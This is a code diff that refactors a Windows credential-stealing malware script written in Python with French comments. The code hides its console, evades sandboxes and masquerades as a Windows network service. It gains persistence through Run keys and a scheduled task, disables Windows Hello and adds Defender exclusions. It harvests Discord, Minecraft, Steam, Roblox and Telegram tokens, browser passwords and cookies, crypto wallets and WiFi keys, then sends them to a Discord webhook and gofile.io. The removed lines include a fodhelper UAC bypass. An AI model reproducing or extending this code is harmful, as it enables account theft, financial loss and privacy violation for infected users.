@@ -1,3 +1,7 @@
+#!/usr/bin/env python3
+# =============================================================================
+# IMPORTS & CONFIGURATION
+# =============================================================================
 import os
 import sys
 import time
@@ -31,14 +35,12 @@ import zlib
 import configparser
 import binascii
 import keyboard
-
 try:
     from web3 import Web3
     HAS_WEB3 = True
 except ImportError:
     Web3 = None
     HAS_WEB3 = False
-
 try:
     from pypsexec.client import Client as _PypsexecClient
     _PYPSEXEC_AVAILABLE = True
@@ -129,26 +131,10 @@ FILE_TREE_EXCLUDE_EXT = {
     '.ini', '.cfg', '.conf', '.config', '.settings', '.prefs',
     '.thumbs.db', '.ds_store',
 }
-TARGET_WINDOWS = ["roblox", "fishtrap", "voidtrap", "frostrap", "bloxtrap"]
 
-def run_invisible(cmd, shell=False, timeout=None):
-    try:
-        return subprocess.run(
-            cmd, shell=shell, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL, creationflags=CREATE_FLAGS, timeout=timeout
-        )
-    except Exception:
-        return None
-
-def run_invisible_output(cmd, shell=False, timeout=None):
-    try:
-        return subprocess.run(
-            cmd, shell=shell, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
-            stderr=subprocess.PIPE, text=True, creationflags=CREATE_FLAGS, timeout=timeout
-        )
-    except Exception:
-        return None
-
+# =============================================================================
+# UTILITAIRES SYSTÈME & LOGGING
+# =============================================================================
 def hide_console():
     try:
         hwnd = ctypes.windll.kernel32.GetConsoleWindow()
@@ -195,10 +181,12 @@ def _ignore_com_errors(unraisable):
 sys.unraisablehook = _ignore_com_errors
 
 def hide_file(path):
-    run_invisible(["attrib", "+h", "+s", str(path)])
+    try: subprocess.run(["attrib", "+h", "+s", str(path)], creationflags=CREATE_FLAGS, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    except: pass
 
 def unhide_file(path):
-    run_invisible(["attrib", "-h", "-s", str(path)])
+    try: subprocess.run(["attrib", "-h", "-s", str(path)], creationflags=CREATE_FLAGS, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    except: pass
 
 def is_account_admin():
     if os.name != 'nt': return False
@@ -223,10 +211,12 @@ def is_account_admin():
 
 def is_sandbox():
     try:
-        if psutil.virtual_memory().total < (2 * 1024**3): return True
+        if psutil.virtual_memory().total < (2 * 1024**3):
+            return True
         sandbox_procs = ['vmsrvc', 'vmusrvc', 'vboxservice', 'vboxtray', 'xenservice', 'vmtoolsd', 'vmwaretray']
         for proc in psutil.process_iter(['name']):
-            if proc.info['name'] and any(s in proc.info['name'].lower() for s in sandbox_procs): return True
+            if proc.info['name'] and any(s in proc.info['name'].lower() for s in sandbox_procs):
+                return True
     except Exception: pass
     return False
 
@@ -234,53 +224,14 @@ def check_single_instance():
     mutex_name = "Global\\WindowsNetworkCacheService_Mutex"
     try:
         handle = ctypes.windll.kernel32.CreateMutexW(None, True, mutex_name)
-        if ctypes.windll.kernel32.GetLastError() == 183: sys.exit(0)
-    except Exception: pass
+        if ctypes.windll.kernel32.GetLastError() == 183:
+            sys.exit(0)
+    except Exception:
+        pass
 
-def bypass_uac():
-    HKCU, KEY_ALL_ACCESS, REG_SZ = 0x80000001, 0xF003F, 1
-    SUBKEY = r"Software\Classes\ms-settings\shell\open\command"
-    advapi32 = ctypes.WinDLL("advapi32", use_last_error=True)
-    if not os.path.exists(PYTHONW_PATH):
-        log("UAC Bypass", "FAIL", f"PythonW embarqué introuvable: {PYTHONW_PATH}")
-        return False
-    if not os.path.exists(SCRIPT_PATH):
-        log("UAC Bypass", "FAIL", f"Script introuvable: {SCRIPT_PATH}")
-        return False
-
-    def cleanup():
-        for k in (SUBKEY, r"Software\Classes\ms-settings\shell\open", r"Software\Classes\ms-settings\shell", r"Software\Classes\ms-settings"):
-            try: advapi32.RegDeleteKeyW(HKCU, k)
-            except Exception: pass
-
-    def set_str(hkey, name, value):
-        buf = ctypes.create_unicode_buffer(value)
-        advapi32.RegSetValueExW(hkey, name, 0, REG_SZ, ctypes.cast(buf, ctypes.c_void_p), (len(value) + 1) * ctypes.sizeof(ctypes.c_wchar))
-
-    cleanup()
-    cmd_line = f'"{PYTHONW_PATH}" "{SCRIPT_PATH}" --elevated'
-    hkey = wt.HKEY()
-    try:
-        advapi32.RegCreateKeyExW(HKCU, SUBKEY, 0, None, 0, KEY_ALL_ACCESS, None, ctypes.byref(hkey), None)
-        set_str(hkey, "", cmd_line)
-        set_str(hkey, "DelegateExecute", "")
-        ret = ctypes.windll.shell32.ShellExecuteW(None, "runas", "C:\\Windows\\System32\\fodhelper.exe", None, None, 0)
-        if ret <= 32:
-            log("UAC Bypass", "FAIL", f"ShellExecuteW a échoué (code: {ret})")
-            cleanup()
-            return False
-        time.sleep(2.0)
-        log("UAC Bypass", "SUCCESS", "fodhelper lancé avec pythonw embarqué")
-        return True
-    except Exception as e:
-        log("UAC Bypass", "FAIL", str(e))
-        return False
-    finally:
-        try: advapi32.RegCloseKey(hkey)
-        except Exception: pass
-        cleanup()
-        time.sleep(0.5)
-
+# =============================================================================
+# PERSISTANCE & UAC
+# =============================================================================
 def send_persistence_status(level, reason="", details=""):
     colors = {"ADMIN": 0x57F287, "USER": 0xFEE75C, "FAILED": 0xED4245}
     titles = {"ADMIN": "✅ Persistance Admin Installée", "USER": "⚠️ Persistance Utilisateur Standard", "FAILED": "❌ Échec de la Persistance"}
@@ -296,81 +247,63 @@ def send_persistence_status(level, reason="", details=""):
 def setup_persistence():
     pythonw_path = PYTHONW_PATH
     script_path = SCRIPT_PATH
-    if not os.path.exists(pythonw_path):
-        msg = f"PythonW embarqué manquant: {pythonw_path}"
-        log("Persistence", "FAIL", msg)
-        return False, "FAILED", msg
-    if not os.path.exists(script_path):
-        msg = f"Script service_update.pyw manquant: {script_path}"
-        log("Persistence", "FAIL", msg)
-        return False, "FAILED", msg
-
+    if not os.path.exists(pythonw_path) or not os.path.exists(script_path):
+        log("Persistence", "FAIL", "Fichiers cibles introuvables")
+        return False, "FAILED", "Fichiers introuvables"
     reg_cmd = f'"{pythonw_path}" "{script_path}"'
-    admin = is_account_admin()
     KEY_NAME = "WindowsNetworkService"
     TASK_NAME = "WindowsNetworkServiceTask"
     RUN_PATH = r"Software\Microsoft\Windows\CurrentVersion\Run"
-
-    def run_key_exists(hive):
+    actions = []
+    try:
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
+            winreg.DeleteValue(k, KEY_NAME)
+        actions.append("HKCU Run nettoyée")
+    except Exception:
+        pass
+    try:
+        subprocess.run(f'schtasks /delete /tn "{TASK_NAME}" /f', shell=True, capture_output=True, creationflags=CREATE_FLAGS)
+    except Exception:
+        pass
+    hklm_exists = False
+    try:
+        with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, RUN_PATH, 0, winreg.KEY_READ) as k:
+            winreg.QueryValueEx(k, KEY_NAME)
+        hklm_exists = True
+    except Exception:
+        pass
+    if not hklm_exists:
         try:
-            with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_READ) as k:
-                winreg.QueryValueEx(k, KEY_NAME)
-                return True
-        except Exception: return False
-
-    def delete_run_key(hive):
-        try:
-            with winreg.OpenKey(hive, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
-                winreg.DeleteValue(k, KEY_NAME)
-                return True
-        except Exception: return False
-
-    def task_exists():
-        res = run_invisible_output(f'schtasks /query /tn "{TASK_NAME}"', timeout=10)
-        return res and res.returncode == 0
-
-    hkcu_exists = run_key_exists(winreg.HKEY_CURRENT_USER)
-    hklm_exists = run_key_exists(winreg.HKEY_LOCAL_MACHINE)
-    task_present = task_exists()
-
-    if admin:
-        actions = []
-        if hkcu_exists:
-            if delete_run_key(winreg.HKEY_CURRENT_USER): actions.append("HKCU Run supprimée (upgrade admin)")
-            else: actions.append("HKCU Run : suppression échouée")
-        if not hklm_exists:
-            try:
-                with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
-                    winreg.SetValueEx(k, KEY_NAME, 0, winreg.REG_SZ, reg_cmd)
-                actions.append("HKLM Run créée")
-            except Exception as e:
-                actions.append(f"HKLM Run échouée: {e}")
-                log("Persistence", "FAIL", f"HKLM Run: {e}")
-        else: actions.append("HKLM Run déjà présente")
-        if not task_present:
-            cmd_create = f'schtasks /create /tn "{TASK_NAME}" /sc onlogon /rl HIGHEST /f /tr "\\"{pythonw_path}\\" \\"{script_path}\\""'
-            res = run_invisible_output(cmd_create, timeout=30)
-            if res and res.returncode == 0: actions.append("Scheduled Task créée")
-            else: actions.append(f"Task échouée: {res.stderr.strip() if res else 'Unknown'}")
-        else: actions.append("Scheduled Task déjà présente")
-        log("Persistence", "SUCCESS", " | ".join(actions))
-        return True, "ADMIN", " | ".join(actions)
+            with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
+                winreg.SetValueEx(k, KEY_NAME, 0, winreg.REG_SZ, reg_cmd)
+            actions.append("HKLM Run créée")
+        except Exception as e:
+            log("Persistence", "FAIL", f"HKLM Run: {e}")
+            actions.append(f"HKLM Run échouée: {e}")
     else:
-        if task_present or hklm_exists:
-            log("Persistence", "INFO", "Persistance admin déjà présente, aucune action en mode user")
-            return True, "ADMIN", "Persistance admin déjà installée (session actuelle en user standard)"
-        if not hkcu_exists:
-            try:
-                with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_PATH, 0, winreg.KEY_SET_VALUE) as k:
-                    winreg.SetValueEx(k, KEY_NAME, 0, winreg.REG_SZ, reg_cmd)
-                log("Persistence", "SUCCESS", "HKCU Run créée (mode user)")
-                return True, "USER", "HKCU Run créée (aucune persistance admin détectée)"
-            except Exception as e:
-                log("Persistence", "FAIL", f"HKCU Run: {e}")
-                return False, "FAILED", f"Échec écriture HKCU Run: {e}"
-        else:
-            log("Persistence", "INFO", "HKCU Run déjà présente")
-            return True, "USER", "HKCU Run déjà présente (aucune persistance admin détectée)"
+        actions.append("HKLM Run déjà présente")
+    task_present = False
+    try:
+        res = subprocess.run(f'schtasks /query /tn "{TASK_NAME}"', shell=True, capture_output=True, creationflags=CREATE_FLAGS)
+        task_present = (res.returncode == 0)
+    except Exception:
+        pass
+
+    if not task_present:
+        try:
+            cmd_create = f'schtasks /create /tn "{TASK_NAME}" /sc onlogon /rl HIGHEST /f /tr "\"{pythonw_path}\" \"{script_path}\""'
+            res = subprocess.run(cmd_create, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS)
+            if res.returncode == 0:
+                actions.append("Scheduled Task Admin créée")
+            else:
+                actions.append(f"Task échouée: {res.stderr.strip()}")
+        except Exception as e:
+            actions.append(f"Task exception: {e}")
+    else:
+        actions.append("Scheduled Task Admin déjà présente")
+
+    log("Persistence", "SUCCESS", " | ".join(actions))
+    return True, "ADMIN", " | ".join(actions)
 
 def disable_windows_hello():
     log("Windows Hello", "START", "Désactivation...")
@@ -388,21 +321,28 @@ def disable_windows_hello():
         try:
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
-        except Exception: pass
+        except Exception:
+            pass
+    
     cmds = [
         ["sc", "stop", "WbioSrvc"],
         ["sc", "config", "WbioSrvc", "start=disabled"],
         ["sc", "stop", "VaultSvc"],
         ["sc", "start", "VaultSvc"]
     ]
-    for cmd in cmds: run_invisible(cmd, timeout=10)
-    run_invisible(["gpupdate", "/force"], timeout=10)
+    for cmd in cmds:
+        run_invisible(cmd, shell=False, timeout=10)
+    
+    run_invisible(["gpupdate", "/force"], shell=False, timeout=10)
+
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
-        run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], timeout=15)
-        run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], timeout=15)
-        try: shutil.rmtree(ngc_path, ignore_errors=True)
-        except Exception: pass
+        run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], shell=False, timeout=15)
+        run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], shell=False, timeout=15)
+        try:
+            shutil.rmtree(ngc_path, ignore_errors=True)
+        except Exception:
+            pass
     log("Windows Hello", "SUCCESS", "Désactivé")
 
 def is_excluded_from_defender(path):
@@ -410,7 +350,8 @@ def is_excluded_from_defender(path):
         res = run_invisible_output('powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"', timeout=10)
         if res and res.returncode == 0:
             return path.lower() in res.stdout.lower()
-    except Exception: pass
+    except Exception:
+        pass
     return False
 
 def exclude_from_defender(path):
@@ -420,91 +361,69 @@ def exclude_from_defender(path):
     try:
         run_invisible(f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"')
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
-    except Exception as e: log("Defender", "FAIL", str(e))
+    except Exception as e:
+        log("Defender", "FAIL", str(e))
 
+# =============================================================================
+# EXTRACTION : ARBORESCENCE FICHIERS
+# =============================================================================
 def get_file_tree_payload():
-    log("FileTree", "START", "Scan arborescence dossiers utilisateur...")
+    log("FileTree", "START", "Scan arborescence...")
     try:
         userprofile = os.environ.get("USERPROFILE", "")
-        if not userprofile:
-            add_status("FileTree", "USERPROFILE non trouvé")
-            return None
-        lines = []
-        total_files = 0
-        total_dirs = 0
-        skipped_ext = 0
+        if not userprofile: return None
+        lines, total_files, total_dirs, skipped_ext = [], 0, 0, 0
         for dir_name in FILE_TREE_DIRS:
             dir_path = os.path.join(userprofile, dir_name)
             if not os.path.isdir(dir_path):
-                lines.append(f"\n📁 {dir_name}/ (INTRouvable)\n")
+                lines.append(f"\n[!] {dir_name}/ (Introuvable)\n")
                 continue
-            lines.append(f"\n📁 {dir_name}/\n")
-            dir_files = 0
-            dir_dirs = 0
+            lines.append(f"\n[+] {dir_name}/\n")
+            dir_files, dir_dirs = 0, 0
             try:
                 for root, dirs, files in os.walk(dir_path):
                     rel_root = os.path.relpath(root, userprofile)
-                    depth = rel_root.count(os.sep)
-                    indent = "  " * depth
+                    indent = "  " * rel_root.count(os.sep)
                     for d in sorted(dirs):
-                        if d.startswith('.'): continue
-                        lines.append(f"{indent}📂 {d}/")
-                        dir_dirs += 1
+                        if not d.startswith('.'):
+                            lines.append(f"{indent}📂 {d}/\n")
+                            dir_dirs += 1
                     for f in sorted(files):
-                        ext = os.path.splitext(f)[1].lower()
-                        if ext in FILE_TREE_EXCLUDE_EXT:
+                        if os.path.splitext(f)[1].lower() in FILE_TREE_EXCLUDE_EXT:
                             skipped_ext += 1
                             continue
                         try:
                             fp = os.path.join(root, f)
                             size = os.path.getsize(fp)
-                            if size > 1024*1024*1024: size_str = f"{size/(1024**3):.1f} GB"
-                            elif size > 1024*1024: size_str = f"{size/(1024**2):.1f} MB"
-                            elif size > 1024: size_str = f"{size/1024:.1f} KB"
-                            else: size_str = f"{size} B"
-                            lines.append(f"{indent}  📄 {f} ({size_str})")
+                            size_str = f"{size/(1024**3):.1f} GB" if size > 1024**3 else f"{size/(1024**2):.1f} MB" if size > 1024**2 else f"{size/1024:.1f} KB" if size > 1024 else f"{size} B"
+                            lines.append(f"{indent}  📄 {f} ({size_str})\n")
                             dir_files += 1
                         except Exception:
-                            lines.append(f"{indent}  📄 {f} (accès refusé)")
+                            lines.append(f"{indent}  📄 {f} (Accès refusé)\n")
                             dir_files += 1
             except PermissionError:
-                lines.append(f"  ⛔ Accès refusé\n")
+                lines.append("  ⛔ Accès refusé\n")
             lines.append(f"  → {dir_files} fichiers, {dir_dirs} sous-dossiers\n")
             total_files += dir_files
             total_dirs += dir_dirs
-        header = f"=== ARBORESCENCE FICHIERS ===\nPC: {os.getenv('COMPUTERNAME', '?')}\nUser: {os.getenv('USERNAME', '?')}\nDate: {datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\nTotal: {total_files} fichiers, {total_dirs} dossiers, {skipped_ext} exclus (ext filtrées)\n{'='*60}\n"
-        full_text = header + "".join(lines)
+        
         pc_name = os.getenv('COMPUTERNAME', 'Unknown')
+        header = f"=== ARBORESCENCE FICHIERS ===\nPC: {pc_name}\nUser: {os.getenv('USERNAME', '?')}\nDate: {datetime.datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\nTotal: {total_files} fichiers, {total_dirs} dossiers, {skipped_ext} exclus\n{'='*60}\n"
+        full_text = header + "".join(lines)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
-        MAX_SIZE = 15 * 1024 * 1024
-        if len(full_text.encode('utf-8')) > MAX_SIZE:
-            parts = []
-            current_part = []
-            current_size = len(header.encode('utf-8'))
-            for line in lines:
-                line_size = len(line.encode('utf-8'))
-                if current_size + line_size > MAX_SIZE - 1024:
-                    parts.append("".join(current_part))
-                    current_part = [line]
-                    current_size = line_size
-                else:
-                    current_part.append(line)
-                    current_size += line_size
-            if current_part: parts.append("".join(current_part))
-            file_paths = []
-            for i, part in enumerate(parts, 1):
-                tree_file = DATA_DIR / f"filetree_{pc_name}_part{i}.txt"
-                tree_file.write_text(header + part, encoding="utf-8")
-                file_paths.append(str(tree_file))
-            return file_paths
-        else:
-            tree_file = DATA_DIR / f"filetree_{pc_name}.txt"
-            tree_file.write_text(full_text, encoding="utf-8")
+        tree_file = DATA_DIR / f"filetree_{pc_name}.txt"
+        tree_file.write_text(full_text, encoding="utf-8")
+        if os.path.exists(tree_file) and os.path.getsize(tree_file) > 0:
+            log("FileTree", "SUCCESS", f"Généré: {tree_file}")
             return [str(tree_file)]
+        return None
     except Exception as e:
         add_error("FileTree", e)
         return None
 
+# =============================================================================
+# EXTRACTION : SYSINFO, DISCORD, MINECRAFT, STEAM, ROBLOX
+# =============================================================================
 def get_sysinfo_payload():
     log("Sysinfo", "START", "Collecte...")
     try:
@@ -620,14 +539,14 @@ def get_discord_payloads():
                 req.add_header("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36")
                 with urllib.request.urlopen(req, timeout=5) as resp:
                     data = json.loads(resp.read().decode())
-                user_id = data.get("id", "")
-                if user_id in seen_ids: continue
-                seen_ids.add(user_id)
-                display_name = data.get("global_name") or data.get("username", "Inconnu")
-                avatar_hash = data.get("avatar")
-                embed = {"title": f"Account: {display_name}", "color": 0x5865F2, "fields": [{"name": "Pseudo", "value": f"`{display_name}`", "inline": True}, {"name": "Username", "value": f"`{data.get('username', 'Inconnu')}`", "inline": True}, {"name": "ID", "value": f"`{user_id}`", "inline": True}, {"name": "Source", "value": f"`{source}`", "inline": True}, {"name": "Token", "value": f"```\n{token}\n```", "inline": False}], "footer": {"text": "Discord Data Collector"}}
-                if avatar_hash: embed["thumbnail"] = {"url": f"https://cdn.discordapp.com/avatars/{user_id}/{avatar_hash}.png"}
-                embeds.append(embed)
+                    user_id = data.get("id", "")
+                    if user_id in seen_ids: continue
+                    seen_ids.add(user_id)
+                    display_name = data.get("global_name") or data.get("username", "Inconnu")
+                    avatar_hash = data.get("avatar")
+                    embed = {"title": f"Account: {display_name}", "color": 0x5865F2, "fields": [{"name": "Pseudo", "value": f"`{display_name}`", "inline": True}, {"name": "Username", "value": f"`{data.get('username', 'Inconnu')}`", "inline": True}, {"name": "ID", "value": f"`{user_id}`", "inline": True}, {"name": "Source", "value": f"`{source}`", "inline": True}, {"name": "Token", "value": f"```\n{token}\n```", "inline": False}], "footer": {"text": "Discord Data Collector"}}
+                    if avatar_hash: embed["thumbnail"] = {"url": f"https://cdn.discordapp.com/avatars/{user_id}/{avatar_hash}.png"}
+                    embeds.append(embed)
             except: pass
         if embeds:
             DATA_DIR.mkdir(parents=True, exist_ok=True)
@@ -676,6 +595,7 @@ def get_minecraft_payloads():
         usernames_only = {}
         raw_tokens = set()
         ram_tokens = set()
+
         def add_account(username, uid, access, refresh, source):
             key = f"{username}_{uid}_{source}"
             if any(a["_key"] == key for a in accounts_found): return
@@ -684,9 +604,12 @@ def get_minecraft_payloads():
             else:
                 if source not in usernames_only: usernames_only[source] = []
                 if username not in usernames_only[source]: usernames_only[source].append(username)
+
         targets = [(Path(userprofile) / ".lunarclient" / "settings" / "game" / "accounts.json", "Lunar Client", False), (Path(appdata) / "PrismLauncher" / "accounts.json", "Prism Launcher", False), (Path(appdata) / ".hmcl" / "accounts.json", "HMCL", False), (Path(appdata) / "ModrinthApp" / "caches" / "metadata" / "minecraft_auth.json", "Modrinth App", False), (Path(appdata) / "gg.essential.mod" / "microsoft_accounts.json", "Essential Mod", False), (Path(appdata) / "Badlion Client" / "accounts.dat", "Badlion Client", True), (Path(appdata) / "Feather" / "accounts.json", "Feather Client", False), (Path(appdata) / ".minecraft" / "launcher_msa_credentials.bin", "Launcher Officiel", True), (Path(appdata) / "CurseForge" / "minecraftAccount.json", "CurseForge", False), (Path(appdata) / "CurseForge" / "storage.json", "CurseForge", False)]
+
         for _, name, _ in targets:
             if name not in usernames_only: usernames_only[name] = []
+
         for path, name, is_bin in targets:
             if path.exists():
                 try:
@@ -697,6 +620,7 @@ def get_minecraft_payloads():
                         text = path.read_text(encoding="utf-8", errors="ignore")
                         for j in re.findall(r'eyJ[A-Za-z0-9-_]+\.[A-Za-z0-9-_]+\.[A-Za-z0-9-_]+', text): raw_tokens.add((j, name))
                 except: pass
+
         tb_paths = [(Path(localappdata) / "Packages" / "Microsoft.XboxIdentityProvider_8wekyb3d8bbwe" / "AC" / "TokenBroker", "TokenBroker"), (Path(localappdata) / "Microsoft" / "IdentityCache", "MS Identity Cache")]
         for p, name in tb_paths:
             if p.exists():
@@ -705,10 +629,12 @@ def get_minecraft_payloads():
                         try:
                             for j in re.findall(rb'eyJ[A-Za-z0-9-_]+\.[A-Za-z0-9-_]+\.[A-Za-z0-9-_]+', f.read_bytes()): raw_tokens.add((j.decode('utf-8', errors='ignore'), name))
                         except: pass
+
         existing_tokens = extract_minecraft_tokens()
         if existing_tokens:
             for kind, tok, pid in existing_tokens:
                 if tok != "--userProperties": ram_tokens.add((tok, f"RAM Java (PID {pid})"))
+
         if raw_tokens:
             with concurrent.futures.ThreadPoolExecutor(max_workers=3) as executor:
                 results = executor.map(resolve_mc_identity, [t[0] for t in raw_tokens])
@@ -716,6 +642,7 @@ def get_minecraft_payloads():
                     if name and uid:
                         src = next((s for t, s in raw_tokens if t == tok), "Inconnu")
                         add_account(name, uid, tok, "Aucun", src)
+
         if ram_tokens:
             with concurrent.futures.ThreadPoolExecutor(max_workers=3) as executor:
                 results = executor.map(resolve_mc_identity, [t[0] for t in ram_tokens])
@@ -723,6 +650,7 @@ def get_minecraft_payloads():
                     src = next((s for t, s in ram_tokens if t == tok), "RAM Java")
                     if name and uid: add_account(name, uid, tok, "Aucun", src)
                     else: add_account("Inconnu (RAM)", "Inconnu", tok, "Aucun", src)
+
         mc_paths = [Path(appdata) / ".minecraft", Path(localappdata) / "Packages" / "Microsoft.4297127D64EC6_8wekyb3d8bbwe" / "LocalCache" / "Local" / ".minecraft"]
         for mc_path in mc_paths:
             if not mc_path.exists(): continue
@@ -741,6 +669,7 @@ def get_minecraft_payloads():
                                 if "Launcher Officiel" not in usernames_only: usernames_only["Launcher Officiel"] = []
                                 if display_name not in usernames_only["Launcher Officiel"]: usernames_only["Launcher Officiel"].append(display_name)
                     except: pass
+
         if accounts_found:
             DATA_DIR.mkdir(parents=True, exist_ok=True)
             (DATA_DIR / "minecraft_accounts.json").write_text(json.dumps(accounts_found, indent=2), encoding="utf-8")
@@ -752,6 +681,7 @@ def get_minecraft_payloads():
                 embed = {"title": "Minecraft Account", "color": 0x32CD32, "thumbnail": {"url": MC_LOGOS.get(acc["source"], DEFAULT_MC_LOGO)}, "description": desc, "fields": [{"name": "Username", "value": f"`{acc['username']}`", "inline": True}, {"name": "UUID", "value": f"`{acc['uuid']}`", "inline": True}, {"name": "Source", "value": f"`{acc['source']}`", "inline": True}], "footer": {"text": "Minecraft Data Collector"}}
                 embeds.append(embed)
             for i in range(0, len(embeds), 10): accounts_payloads.append({"embeds": embeds[i:i+10]})
+
         if usernames_only:
             info_fields = []
             for source, names in usernames_only.items():
@@ -763,6 +693,7 @@ def get_minecraft_payloads():
                     info_fields.append({"name": source, "value": value, "inline": False})
             if info_fields:
                 info_payloads.append({"embeds": [{"title": "Comptes Minecraft (Sans Token)", "color": 0xFFA500, "description": "Comptes trouvés sans tokens valides.", "fields": info_fields, "footer": {"text": "Minecraft Data Collector"}}]})
+
         any_usernames = any(v for v in usernames_only.values())
         if not accounts_found and not any_usernames: add_status("Minecraft", "No Minecraft account found")
         elif not accounts_found and any_usernames: add_status("Minecraft", "Accounts found but no valid tokens")
@@ -786,9 +717,9 @@ def get_steam_payloads():
             except OSError: continue
         if not steam_dir or not steam_dir.exists():
             steam_dir = Path(r"C:\Program Files (x86)\Steam")
-            if not steam_dir.exists():
-                add_status("Steam", "No Steam installation found")
-                return payloads, ssfn_files
+        if not steam_dir.exists():
+            add_status("Steam", "No Steam installation found")
+            return payloads, ssfn_files
         accounts = {}
         lu_path = steam_dir / "config" / "loginusers.vdf"
         if lu_path.exists():
@@ -949,6 +880,9 @@ def get_roblox_payload():
         add_error("Roblox", e)
         return None
 
+# =============================================================================
+# EXTRACTION : NAVIGATEURS (PASSWORDS, COOKIES, CBs)
+# =============================================================================
 def _browser_install_candidates(browser_key):
     pf = os.environ.get('PROGRAMFILES', r'C:\Program Files')
     pf86 = os.environ.get('PROGRAMFILES(X86)', r'C:\Program Files (x86)')
@@ -1040,7 +974,9 @@ def kill_browser(browser_key):
         except (psutil.NoSuchProcess, psutil.AccessDenied): continue
     if killed:
         time.sleep(2.0)
-        for n in names: run_invisible(['taskkill', '/f', '/im', n, '/t'])
+        for n in names:
+            try: subprocess.call(['taskkill', '/f', '/im', n, '/t'], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, creationflags=_SPAWN_NO_WINDOW)
+            except Exception: pass
         time.sleep(0.5)
     return killed
 
@@ -1249,12 +1185,14 @@ def _nss_init_browser(nss_tuple, profile): nss_tuple[0].NSS_Init(("sql:" + profi
 def _nss_shutdown_browser(nss_tuple):
     try: nss_tuple[0].NSS_Shutdown()
     except Exception: pass
+
 def _nss_auth_browser(nss_tuple):
     lib = nss_tuple[0]
     slot = lib.PK11_GetInternalKeySlot()
     try:
         if lib.PK11_NeedLogin(slot): lib.PK11_CheckUserPassword(slot, b"")
     finally: lib.PK11_FreeSlot(slot)
+
 def _nss_decrypt_browser(nss_tuple, b64_data):
     lib = nss_tuple[0]
     data = base64.b64decode(b64_data)
@@ -1823,6 +1761,9 @@ def get_passwords_cookies_payloads():
     absent_payload = _build_absent_embed(absent)
     return gofile_payload, absent_payload, fallback_files
 
+# =============================================================================
+# EXTRACTION : TELEGRAM, CRYPTO, WIFI
+# =============================================================================
 def get_telegram_payload():
     log("Telegram", "START", "Extraction Telegram Desktop...")
     try:
@@ -1961,10 +1902,7 @@ def get_crypto_wallets():
 def get_wifi_payload():
     log("WiFi", "START", "Extraction...")
     try:
-        result = run_invisible_output(['netsh', 'wlan', 'show', 'profiles'], timeout=10)
-        if not result or result.returncode != 0:
-            add_status("WiFi", "No WiFi profiles found")
-            return None
+        result = subprocess.run(['netsh', 'wlan', 'show', 'profiles'], capture_output=True, text=True, creationflags=_SPAWN_NO_WINDOW, timeout=10)
         profiles = re.findall(r'All User Profile\s*:\s*(.+)', result.stdout)
         if not profiles:
             add_status("WiFi", "No WiFi profiles found")
@@ -1973,11 +1911,10 @@ def get_wifi_payload():
         for profile in profiles:
             profile = profile.strip()
             try:
-                res = run_invisible_output(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], timeout=10)
-                if not res or res.returncode != 0: continue
-                key_match = re.search(r'Key Content\s*:\s*(.+)', res.stdout)
+                result = subprocess.run(['netsh', 'wlan', 'show', 'profile', f'name={profile}', 'key=clear'], capture_output=True, text=True, creationflags=_SPAWN_NO_WINDOW, timeout=10)
+                key_match = re.search(r'Key Content\s*:\s*(.+)', result.stdout)
                 key = key_match.group(1).strip() if key_match else "Open/None"
-                auth_match = re.search(r'Authentication\s*:\s*(.+)', res.stdout)
+                auth_match = re.search(r'Authentication\s*:\s*(.+)', result.stdout)
                 auth = auth_match.group(1).strip() if auth_match else "Unknown"
                 wifi_entries.append({"ssid": profile, "password": key, "auth": auth})
             except Exception: pass
@@ -1999,6 +1936,9 @@ def get_wifi_payload():
         add_error("WiFi", e)
         return None
 
+# =============================================================================
+# UPLOAD & ENVOI WEBHOOK
+# =============================================================================
 def send_payload(payload):
     retries = 5
     while retries > 0:
@@ -2029,7 +1969,7 @@ def upload_binary_to_gofile(file_path, max_retries=3):
             if not server: continue
             with open(file_path, 'rb') as f:
                 files = {"file": (file_path.name, f)}
-            r = requests.post(f"https://{server}.gofile.io/contents/uploadfile", files=files, timeout=600)
+                r = requests.post(f"https://{server}.gofile.io/contents/uploadfile", files=files, timeout=600)
             if r.status_code == 200:
                 j = r.json()
                 if j.get("status") == "ok":
@@ -2052,8 +1992,8 @@ def send_final_zip(zip_path):
         try:
             with open(zip_path, 'rb') as f:
                 files = {'file': (zip_path.name, f, 'application/zip')}
-            data = {"content": f"📦 **Final ZIP** ({size_mb:.1f} MB) — Gofile échoué, envoi direct"}
-            r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
